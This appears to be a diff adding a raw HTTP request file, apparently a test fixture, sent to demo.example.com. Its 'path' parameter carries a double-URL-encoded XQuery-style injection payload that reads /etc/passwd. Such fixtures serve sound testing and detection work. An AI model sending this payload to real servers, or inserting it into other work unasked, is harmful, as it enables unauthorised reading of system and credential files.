@@ -1,0 +1,4 @@
+GET /a?path=for%2B%2524u%2Bin%2Bdoc%2528%2527%252Fetc%252Fpasswd%2527%2529%2Breturn%2B%2524u HTTP/1.1
+Host: demo.example.com
+Connection: close
+
